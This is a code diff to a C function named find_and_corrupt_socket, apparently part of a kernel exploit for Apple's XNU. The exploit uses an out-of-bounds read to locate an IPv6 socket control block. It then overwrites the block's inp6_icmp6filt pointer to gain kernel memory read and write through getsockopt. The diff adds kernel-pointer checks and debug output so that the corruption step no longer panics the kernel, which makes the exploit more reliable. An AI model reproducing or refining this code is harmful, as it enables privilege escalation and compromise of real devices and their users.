@@ -607,7 +607,17 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 			if (found) {
 				pcbStartOffset = (uint64_t)found - (uint64_t)readBuffer & 0xFFFFFFFFFFFFFC00;
 				uint64_t gencnt = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + 0x78);
-				if (gencnt >= firstPcbId && gencnt <= lastPcbId) {
+				uint64_t nextPcb = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + 0x28);
+				uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_PCB_SOCKET);
+				/* The executable name also appears in our own user pages, so
+				 * this path needs the same kernel-pointer sanity checks the
+				 * gencnt path uses.  Without them a text page is taken for a
+				 * PCB and the filter hijack writes a user address into
+				 * inp6_icmp6filt, which panics in copy_validate_kernel_addr
+				 * the moment getsockopt() reads it back. */
+				if (gencnt >= firstPcbId && gencnt <= lastPcbId &&
+				    (nextPcb & 0xFFFF000000000000ULL) == 0xFFFF000000000000ULL &&
+				    (sockPtr & 0xFFFF000000000000ULL) == 0xFFFF000000000000ULL) {
 					targetFound = true;
 					break;
 				}
@@ -647,6 +657,13 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		uint64_t icmp6Filter = *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT);
 		printf("[+] inpListNextPointer: %#llx\n", inpListNextPointer);
 		printf("[+] icmp6Filter: %#llx\n", icmp6Filter);
+		/* Never let a user address become inp6_icmp6filt: getsockopt() copies
+		 * from it in kernel context and copyio panics on a non-kernel source. */
+		if ((inpListNextPointer & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			printf("[-] candidate rejected: next %#llx is not a kernel pointer\n",
+			       inpListNextPointer);
+			return -1;
+		}
 		rwSocketPcb = inpListNextPointer;
 		memcpy(writeBuffer, readBuffer, OOB_SIZE);
 		*(uint64_t *)((uintptr_t)writeBuffer + pcbStartOffset + OFFSET_ICMP6FILT) = inpListNextPointer + OFFSET_ICMP6FILT;
@@ -674,6 +691,8 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		}
 		int sock = fileport_makefd((fileport_t)socketPorts[controlSocketIdx].unsignedLongLongValue);
 		socklen_t len = GETSOCKOPT_READ_LEN;
+		printf("[i] probing idx %d fd=%d target=%#llx\n", controlSocketIdx, sock,
+		       inpListNextPointer + OFFSET_ICMP6FILT);
 		int res = getsockopt(sock, IPPROTO_ICMPV6, ICMP6_FILTER, getsockoptReadData, &len);
 		if (res != 0) {
 			printf("[-] getsockopt failed!!!\n");
